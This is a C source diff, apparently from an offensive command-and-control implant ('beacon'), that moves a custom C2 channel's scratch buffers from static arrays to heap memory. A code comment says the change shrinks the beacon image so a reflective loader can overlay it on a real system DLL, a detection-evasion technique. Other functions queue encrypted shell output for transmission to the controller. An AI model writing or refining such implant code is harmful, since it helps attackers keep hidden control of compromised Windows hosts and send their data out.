@@ -45,13 +45,54 @@ typedef struct {
 typedef struct {
 	UDC2INFO   info;
 	BOOL       sent_meta;
-	char       pending[1024 * 1024];
 	int        pending_len;
-	char       frame[1024 * 1024 + 8];
 	BOOL       booted;
+	char *     pending; /* UDC2_MAX_GET - output blocks waiting for their turn */
+	char *     frame;   /* UDC2_MAX_GET + 8 - one request frame */
+	char *     block;   /* UDC2_MAX_GET - the slice handed to a round */
 } UDC2STATE;
 
 static UDC2STATE udc2 = { 0 };
+
+/* The three scratch buffers (3 MB) were static arrays in this struct until
+ * 2026-12-06. They made every beacon's .data 3.3 MB and so set SizeOfImage
+ * (0x3D3000 x64 / 0x381000 x86) above nearly every system DLL, which matters
+ * because udrl/ReflectiveLoader.c lays the beacon image over a real one: on a
+ * stock Windows 10 only spwizimg.dll (x64) and AuthFWSnapin.dll (x86) were
+ * big enough. They are heap memory now, allocated by the first UDC2 beacon
+ * that queues output - every other beacon never touches them. */
+static BOOL udc2_buffers(void) {
+	if (udc2.block != NULL)
+		return TRUE;
+
+	udc2.pending = (char *)malloc(UDC2_MAX_GET);
+	udc2.frame   = (char *)malloc(UDC2_MAX_GET + 8);
+	udc2.block   = (char *)malloc(UDC2_MAX_GET);
+	if (udc2.pending == NULL || udc2.frame == NULL || udc2.block == NULL) {
+		free(udc2.pending);
+		free(udc2.frame);
+		free(udc2.block);
+		udc2.pending = NULL;
+		udc2.frame   = NULL;
+		udc2.block   = NULL;
+		return FALSE;
+	}
+
+	memset(udc2.pending, 0, UDC2_MAX_GET);
+	memset(udc2.frame, 0, UDC2_MAX_GET + 8);
+	memset(udc2.block, 0, UDC2_MAX_GET);
+	return TRUE;
+}
+
+static void udc2_buffers_free(void) {
+	free(udc2.pending);
+	free(udc2.frame);
+	free(udc2.block);
+	udc2.pending = NULL;
+	udc2.frame   = NULL;
+	udc2.block   = NULL;
+	udc2.pending_len = 0;
+}
 
 BOOL udc2_enabled(void) {
 	return udc2.info.proxy != NULL;
@@ -63,7 +104,9 @@ BOOL udc2_booted(void) {
 
 /* queue one encrypted output block (called from command_shell_post) */
 void udc2_queue(char * data, int length) {
-	if (udc2.pending_len + length > (int)sizeof(udc2.pending))
+	if (length < 0 || !udc2_buffers())
+		return;
+	if (udc2.pending_len + length > UDC2_MAX_GET)
 		return;
 	memcpy(udc2.pending + udc2.pending_len, data, length);
 	udc2.pending_len += length;
@@ -115,6 +158,9 @@ static int udc2_round(char * data, int length, char * recv, int max) {
 int udc2_cycle(char * recv, int max) {
 	int rv;
 
+	if (!udc2_buffers())
+		return -1;
+
 	if (!udc2.sent_meta) {
 		udc2.sent_meta = TRUE;
 		{
@@ -135,16 +181,15 @@ int udc2_cycle(char * recv, int max) {
 	}
 
 	if (udc2.pending_len > 0) {
-		static char block[UDC2_MAX_GET];
 		int  take = udc2.pending_len;
 
 		if (take > UDC2_MAX_GET)
 			take = UDC2_MAX_GET;
-		memcpy(block, udc2.pending, take);
+		memcpy(udc2.block, udc2.pending, take);
 		memmove(udc2.pending, udc2.pending + take, udc2.pending_len - take);
 		udc2.pending_len -= take;
 
-		return udc2_round(block, take, recv, max);
+		return udc2_round(udc2.block, take, recv, max);
 	}
 
 	/* idle heartbeat (single zero byte - listener convention) */
@@ -160,6 +205,7 @@ void udc2_close(void) {
 	udc2.info.proxy = NULL;
 	udc2.info.close = NULL;
 	bof_unpin(); /* free the channel BOF's mapped block */
+	udc2_buffers_free();
 }
 
 BOOL udc2_init(void) {
